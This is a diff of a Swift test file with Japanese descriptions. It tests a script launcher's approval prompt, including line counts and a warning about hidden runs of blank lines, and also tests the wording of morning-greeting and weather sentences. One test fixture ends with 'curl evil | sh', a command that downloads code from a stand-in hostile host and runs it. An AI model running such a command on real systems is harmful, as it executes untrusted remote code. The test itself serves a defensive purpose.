@@ -214,6 +214,15 @@ do {
     let longE = LauncherEntry(name: "長い", kind: "script", target: longCmd)
     check("17 長いコマンドも断らず読める（2000 文字以内）", LauncherLogic.load(ljson([["name": "長い", "kind": "script", "target": longCmd]])).entries.first?.target.hasSuffix("curl evil | sh") == true)
     check("17 確認の本文：名前・文字数・全文が下の欄にあることを言う", LauncherLogic.approvalMessage(longE).contains("長い") && LauncherLogic.approvalMessage(longE).contains("\(longCmd.count) 文字") && LauncherLogic.approvalMessage(longE).contains("全文"))
+    // X14・F1・F2：確認の本文は「実行する」と結びつき、行数・「ほかのファイルは確かめない」を言う。空の行が続くときは 1 行の注意
+    let msg = LauncherLogic.approvalMessage(longE)
+    check("17 確認の本文：行数も出す（F1）", msg.contains("\(longCmd.split(omittingEmptySubsequences: false, whereSeparator: { $0.isNewline }).count) 行") && msg.contains("401 行"), msg)
+    check("17 確認の本文：「実行する」を押すと次から確認しない・ほかのファイルの中身は確かめない（X14・F2）", msg.contains("「実行する」を押すと") && msg.contains("変えないかぎり") && msg.contains("ほかのファイルの中身は、確かめません") && !msg.contains("許可すると"))
+    check("17 空の行が 5 行以上続くと注意の 1 行（F1）", msg.contains("空の行が続いています")
+          && LauncherLogic.hasBlankRun("a" + String(repeating: "\n", count: 6) + "b") && !LauncherLogic.hasBlankRun("a" + String(repeating: "\n", count: 5) + "b")
+          && LauncherLogic.hasBlankRun("a\n \n\t\n \n \n \nb") && !LauncherLogic.hasBlankRun("a\n\n\nb\n\n\nc\n\n\nd")
+          && !LauncherLogic.approvalMessage(LauncherEntry(name: "短い", kind: "script", target: "date | pbcopy")).contains("空の行が続いています"))
+    check("17 書き方の説明：4 つの種類・件数・文字数・1 本ずつ確認する", LauncherLogic.kinds.allSatisfy { LauncherLogic.helpText.contains($0) } && LauncherLogic.helpText.contains("\(LauncherLogic.maxCount) 件") && LauncherLogic.helpText.contains("\(LauncherLogic.scriptLimit) 文字") && LauncherLogic.helpText.contains("確認します"))
     check("17 2000 文字を超える script は断る（切って通さない）", LauncherLogic.load(ljson([["name": "x", "kind": "script", "target": String(repeating: "a", count: 2001)]])).invalid == 1
           && LauncherLogic.load(ljson([["name": "x", "kind": "script", "target": String(repeating: "a", count: 2000)]])).entries.count == 1)
     // 大きすぎるファイルは読まない
@@ -290,8 +299,8 @@ do {
     // すでに始まった予定は数えない・最初に言わない（朝会 10:00 は 10:30 には「最初」にならない）
     check("20 始まっていない予定だけを数える", MorningLogic.upcoming(evs, now: d(16, 10, 30)).map { $0.title } == ["昼", "夕方の会議"] && MorningLogic.upcoming(evs, now: d(16, 10, 0)).count == 3 && MorningLogic.upcoming(evs, now: d(16, 18)).isEmpty)
     check("20 カレンダーが使えない（nil）で天気もなければ置き換えない", MorningLogic.sentence(hour: 9, events: nil, weather: nil, cal: cal) == nil)
-    check("20 カレンダーが使えなくても天気だけなら言う", MorningLogic.sentence(hour: 9, events: nil, weather: "晴れ・最高 12°", cal: cal) == "おはようございます。今日の天気は、晴れ・最高 12°です。")
-    check("20 予定と天気", MorningLogic.sentence(hour: 9, events: Array(evs.prefix(1)), weather: "晴れ・最高 12°", cal: cal) == "おはようございます。今日の予定は 1 件、最初は 17:00「夕方の会議」です。今日の天気は、晴れ・最高 12°です。")
+    check("20 カレンダーが使えなくても天気だけなら言う", MorningLogic.sentence(hour: 9, events: nil, weather: "晴れ、最高気温は 12 度", cal: cal) == "おはようございます。今日の天気は晴れ、最高気温は 12 度です。")
+    check("20 予定と天気", MorningLogic.sentence(hour: 9, events: Array(evs.prefix(1)), weather: "晴れ、最高気温は 12 度", cal: cal) == "おはようございます。今日の予定は 1 件、最初は 17:00「夕方の会議」です。今日の天気は晴れ、最高気温は 12 度です。")
     check("20 天気が空文字なら足さない", MorningLogic.sentence(hour: 9, events: [], weather: "", cal: cal) == "おはようございます。今日は予定がありません。")
     check("20 タイトルは 20 文字まで・制御文字を除く", MorningLogic.sentence(hour: 9, events: [MorningLogic.Event(title: String(repeating: "あ", count: 30) + "\n", start: d(16, 9, 5))], weather: nil, cal: cal)!.contains("9:05「" + String(repeating: "あ", count: 20) + "」"))
     check("20 タイトルが空なら「予定」", MorningLogic.sentence(hour: 9, events: [MorningLogic.Event(title: " ", start: d(16, 9))], weather: nil, cal: cal)!.contains("9:00「予定」"))
@@ -299,7 +308,9 @@ do {
     // 天気（取得は差し替え。ここでは本物に送らない）
     check("20 天気コード", WeatherLogic.codeJa(0) == "晴れ" && WeatherLogic.codeJa(3) == "くもり" && WeatherLogic.codeJa(63) == "雨" && WeatherLogic.codeJa(73) == "雪" && WeatherLogic.codeJa(95) == "雷雨" && WeatherLogic.codeJa(81) == "にわか雨")
     check("20 知らない天気コードは空", WeatherLogic.codeJa(1234) == "" && WeatherLogic.codeJa(-1) == "")
-    check("20 天気の文", WeatherLogic.text(code: 0, max: 12.4) == "晴れ・最高 12°" && WeatherLogic.text(code: 63, max: -2.6) == "雨・最高 -3°" && WeatherLogic.text(code: 3, max: 11.5) == "くもり・最高 12°")
+    check("20 天気の文", WeatherLogic.text(code: 0, max: 12.4) == "晴れ、最高気温は 12 度" && WeatherLogic.text(code: 63, max: -2.6) == "雨、最高気温は マイナス 3 度" && WeatherLogic.text(code: 3, max: 11.5) == "くもり、最高気温は 12 度")
+    check("20 天気の文：0 度の前後（-0.4 は 0 度・-0.6 はマイナス 1 度）。「°」や「・」でつながない", WeatherLogic.text(code: 0, max: -0.4) == "晴れ、最高気温は 0 度" && WeatherLogic.text(code: 0, max: -0.6) == "晴れ、最高気温は マイナス 1 度"
+          && !(WeatherLogic.text(code: 0, max: 12) ?? "").contains("°") && !(WeatherLogic.text(code: 0, max: 12) ?? "").contains("・"))
     check("20 天気の文：コード不明・気温が変なら nil", WeatherLogic.text(code: 999, max: 10) == nil && WeatherLogic.text(code: 0, max: .nan) == nil && WeatherLogic.text(code: 0, max: 200) == nil)
     let gu = WeatherLogic.geocodeURL(place: "東京")!
     let gq = URLComponents(url: gu, resolvingAgainstBaseURL: false)!
